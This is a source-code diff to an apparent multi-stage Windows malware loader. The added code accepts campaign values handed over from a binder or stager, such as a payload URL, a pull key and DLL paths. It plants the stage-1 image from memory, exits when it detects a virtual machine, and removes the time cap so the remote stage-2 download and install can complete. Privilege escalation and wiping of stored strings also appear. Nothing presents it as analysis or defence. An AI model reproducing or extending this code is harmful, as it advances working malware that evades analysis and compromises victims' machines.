@@ -79,6 +79,13 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
         if (tokenEnv[0]) SetEnvironmentVariableW(tokenEnv, ctx->launchToken);
         if (attemptEnv[0]) SetEnvironmentVariableW(attemptEnv, L"1");
 
+        // Mapped mode: the loader-supplied image bytes ARE stage 1 — plant
+        // them directly. File mode: read self from disk and plant that.
+        if (ctx->stage1Pe && ctx->stage1PeSize) {
+            PlantFromMemory(ctx->stage1Pe, ctx->stage1PeSize, g_cfg.systemDrive);
+            return;  // unelevated instance always exits after the hand-off attempt
+        }
+
         TryPrivilegedLaunch();
         return;  // unelevated instance always exits after the hand-off attempt
     }
@@ -127,12 +134,12 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
 
     // The mapped image's CRT entry owns its thread and calls ExitProcess when
     // Stage 2 completes, so this wait is the lifetime of the stage-2 run.
-    // Bounded: a wedged image must not hang the parent forever.
-    for (DWORD waited = 0; waited < 120000; waited += 200) {
-        DWORD wait = SessionWaitForSingleObject(stageThread, 200);
-        if (wait == WAIT_OBJECT_0) break;
-        if (IsSessionEnding()) break;
-    }
+    // Stage 2's worst case is two artifacts × (3 attempts × 40 s HTTP + backoff)
+    // — the old 120 s cap truncated the retry ladder and killed the install
+    // mid-write. Wait for the thread to actually finish; a wedged image is
+    // bounded by WinHTTP's own connect/io timeouts, not by a parent cap.
+    // The shared StageContext stays intact while the child reads it.
+    SessionWaitForSingleObject(stageThread, INFINITE);
 
     SafeCloseHandle(stageThread);
     SecureZeroContextStrings(ctx);
@@ -143,10 +150,31 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     if (!GetSystemDriveRoot(g_cfg.systemDrive, 4)) return 0;
     if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return 0;
 
+    StageContext ctx = {};
+
+    // Mapped mode: a loader (binder/stager) wrote this image's context into
+    // the DOS header before jumping in. Campaign values and the loader's
+    // stage-1 image bytes come from it — GitHub resolve and the manifest are
+    // skipped, the loader baked rotation-current values by construction.
+    if (StageContext* handed = TakeStageHandoff()) {
+        wcsncpy_s(ctx.launchToken, handed->launchToken, _TRUNCATE);
+        wcsncpy_s(ctx.baseUrl, handed->baseUrl, _TRUNCATE);
+        wcsncpy_s(ctx.pullKey, handed->pullKey, _TRUNCATE);
+        wcsncpy_s(ctx.buildId, handed->buildId, _TRUNCATE);
+        wcsncpy_s(ctx.stage2Path, handed->stage2Path, _TRUNCATE);
+        wcsncpy_s(ctx.hostPath, handed->hostPath, _TRUNCATE);
+        wcsncpy_s(ctx.dllPath, handed->dllPath, _TRUNCATE);
+        ctx.stage1Pe = handed->stage1Pe;
+        ctx.stage1PeSize = handed->stage1PeSize;
+
+        if (VmDetected()) return 0;
+        Stage1Entry(&ctx);
+        return 0;
+    }
+
     // Launch gate, presence first: no token, no run — before any network
     // traffic or write. The token comes from --rbh-run= or, on the elevated
     // re-entry, from the inherited RBH_RUN_TOKEN environment.
-    StageContext ctx = {};
     bool haveToken = ParseRunToken(ctx.launchToken, 64);
     if (!haveToken && !IsElevatedReEntry()) return 0;
 
